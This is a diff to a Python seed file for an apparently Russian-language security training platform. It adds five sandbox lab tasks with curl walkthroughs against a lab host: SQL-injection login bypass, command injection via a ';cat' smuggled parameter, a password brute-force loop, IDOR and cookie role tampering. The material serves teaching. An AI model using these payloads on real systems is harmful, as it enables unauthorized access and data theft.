@@ -126,6 +126,147 @@ iptables -P INPUT DROP
 Подсказка: правила `lo` и `ESTABLISHED,RELATED` должны идти до `INPUT DROP`,
 иначе рабочие соединения будут закрыты."""
 
+SQLI_LOGIN_DESCRIPTION = """Форма входа на `target:8080` собирает SQL-запрос
+конкатенацией строк и не проверяет ввод. Ваша задача — обойти проверку пароля
+и получить учебный флаг.
+
+1. Запустите песочницу и откройте терминал.
+2. Посмотрите на форму входа:
+
+```sh
+curl -i http://target:8080/login
+```
+
+3. Отправьте логин с инъекцией в поле `username`:
+
+```sh
+curl -i -X POST http://target:8080/login --data-urlencode "username=' OR '1'='1'--" --data-urlencode "password=x"
+```
+
+4. В ответе будет строка с флагом `SL{...}`. Запишите флаг в файл:
+
+```sh
+echo "ФЛАГ" > /home/student/sqli.txt
+```
+
+5. Нажмите «Проверить задание».
+
+Подсказка: кавычка закрывает строку, `--` комментирует остаток запроса,
+а условие `'1'='1` всегда истинно."""
+
+COMMAND_INJECTION_DESCRIPTION = """Диагностический маршрут `target:8080/diag`
+принимает имя хоста и передаёт его в shell без проверки. Ваша задача —
+выполнить свою команду и получить учебный флаг.
+
+1. Запустите песочницу и откройте терминал.
+2. Проверьте обычный запрос:
+
+```sh
+curl "http://target:8080/diag?host=127.0.0.1"
+```
+
+3. Добавьте к параметру `host` разделитель команд и прочитайте файл с флагом:
+
+```sh
+curl "http://target:8080/diag?host=127.0.0.1;cat /tmp/securelab_cmdinj_flag.txt"
+```
+
+4. Запишите полученный флаг в файл:
+
+```sh
+echo "ФЛАГ" > /home/student/cmdinj.txt
+```
+
+5. Нажмите «Проверить задание».
+
+Подсказка: команды в shell разделяют `;`, `&&` и `|`; сервер не должен
+передавать ввод пользователя в оболочку."""
+
+WEB_BRUTEFORCE_DESCRIPTION = """Форма `target:8080/admin-login` проверяет пароль
+без ограничения числа попыток. В песочнице лежит учебный словарь
+`/opt/securelab/wordlists/passwords.txt`.
+
+1. Запустите песочницу и откройте терминал.
+2. Посмотрите на форму входа:
+
+```sh
+curl -i http://target:8080/admin-login
+```
+
+3. Переберите пароли из словаря и запомните тот, при котором сервер отвечает `200`:
+
+```sh
+for p in $(cat /opt/securelab/wordlists/passwords.txt); do
+  code=$(curl -s -o /dev/null -w '%{http_code}' -X POST -d "password=$p" http://target:8080/admin-login)
+  echo "$code $p"
+done
+```
+
+4. Запишите найденный пароль в файл:
+
+```sh
+echo "ПАРОЛЬ" > /home/student/bruteforce.txt
+```
+
+5. Нажмите «Проверить задание».
+
+Подсказка: успешный вход возвращает `200`, неверный пароль — `401`."""
+
+IDOR_ACCESS_DESCRIPTION = """Маршрут `target:8080/api/profile` возвращает профиль
+по номеру `id` и не проверяет, кому он принадлежит. Ваша задача — прочитать
+чужой профиль и получить учебный флаг.
+
+1. Запустите песочницу и откройте терминал.
+2. Откройте свой профиль:
+
+```sh
+curl "http://target:8080/api/profile?id=1"
+```
+
+3. Запросите профиль с другим идентификатором:
+
+```sh
+curl "http://target:8080/api/profile?id=2"
+```
+
+4. В ответе будет строка с флагом. Запишите флаг в файл:
+
+```sh
+echo "ФЛАГ" > /home/student/idor.txt
+```
+
+5. Нажмите «Проверить задание».
+
+Подсказка: IDOR — это доступ к объекту по прямому идентификатору без проверки
+прав на сервере."""
+
+COOKIE_TAMPERING_DESCRIPTION = """Страница `target:8080/cabinet` решает, показывать
+ли админский раздел, только по значению cookie `role`. Ваша задача — подменить
+cookie и получить учебный флаг.
+
+1. Запустите песочницу и откройте терминал.
+2. Запросите страницу без cookie:
+
+```sh
+curl -i http://target:8080/cabinet
+```
+
+3. Подставьте роль администратора в заголовке `Cookie`:
+
+```sh
+curl -i -H "Cookie: role=admin" http://target:8080/cabinet
+```
+
+4. В ответе будет строка с флагом. Запишите флаг в файл:
+
+```sh
+echo "ФЛАГ" > /home/student/cookie.txt
+```
+
+5. Нажмите «Проверить задание».
+
+Подсказка: сервер не должен доверять роли, которую клиент хранит в cookie."""
+
 # Описания из предыдущего сида: нужны, чтобы обновить уже созданные сценарии
 # при повторном `flask init-db` и не затирать ручные правки из админки.
 LEGACY_DESCRIPTIONS = {
@@ -264,6 +405,84 @@ DEMO_SCENARIOS = [
         "target_host": "target",
         "check_script": "/opt/securelab/checks/firewall_rules.sh",
         "order_index": 5,
+    },
+    {
+        "slug": "sqli-login",
+        "title": "SQL-инъекция: обход входа",
+        "summary": (
+            "Обойдите проверку пароля через SQL-инъекцию в форме входа и получите учебный флаг."
+        ),
+        "description": SQLI_LOGIN_DESCRIPTION,
+        "difficulty": "Средний",
+        "category": "Сетевые атаки",
+        "estimated_minutes": 15,
+        "points": 120,
+        "target_host": "target",
+        "check_script": "/opt/securelab/checks/sqli_login.sh",
+        "order_index": 10,
+    },
+    {
+        "slug": "command-injection",
+        "title": "Command Injection в диагностике",
+        "summary": (
+            "Используйте непроверенный параметр диагностического маршрута, "
+            "чтобы выполнить команду на учебном узле."
+        ),
+        "description": COMMAND_INJECTION_DESCRIPTION,
+        "difficulty": "Средний",
+        "category": "Сетевые атаки",
+        "estimated_minutes": 15,
+        "points": 120,
+        "target_host": "target",
+        "check_script": "/opt/securelab/checks/command_injection.sh",
+        "order_index": 11,
+    },
+    {
+        "slug": "web-bruteforce",
+        "title": "Подбор пароля веб-формы",
+        "summary": (
+            "Переберите учебный словарь паролей и найдите пароль, "
+            "который принимает форма администратора."
+        ),
+        "description": WEB_BRUTEFORCE_DESCRIPTION,
+        "difficulty": "Средний",
+        "category": "Сетевые атаки",
+        "estimated_minutes": 20,
+        "points": 120,
+        "target_host": "target",
+        "check_script": "/opt/securelab/checks/web_bruteforce.sh",
+        "order_index": 12,
+    },
+    {
+        "slug": "idor-access",
+        "title": "IDOR: чужой профиль по ID",
+        "summary": (
+            "Прочитайте профиль другого пользователя по прямому идентификатору "
+            "и получите учебный флаг."
+        ),
+        "description": IDOR_ACCESS_DESCRIPTION,
+        "difficulty": "Средний",
+        "category": "Сетевые атаки",
+        "estimated_minutes": 15,
+        "points": 120,
+        "target_host": "target",
+        "check_script": "/opt/securelab/checks/idor_access.sh",
+        "order_index": 13,
+    },
+    {
+        "slug": "cookie-tampering",
+        "title": "Подмена cookie роли",
+        "summary": (
+            "Подмените cookie с ролью и получите доступ к админскому разделу учебного узла."
+        ),
+        "description": COOKIE_TAMPERING_DESCRIPTION,
+        "difficulty": "Средний",
+        "category": "Сетевые атаки",
+        "estimated_minutes": 15,
+        "points": 120,
+        "target_host": "target",
+        "check_script": "/opt/securelab/checks/cookie_tampering.sh",
+        "order_index": 14,
     },
 ]
 
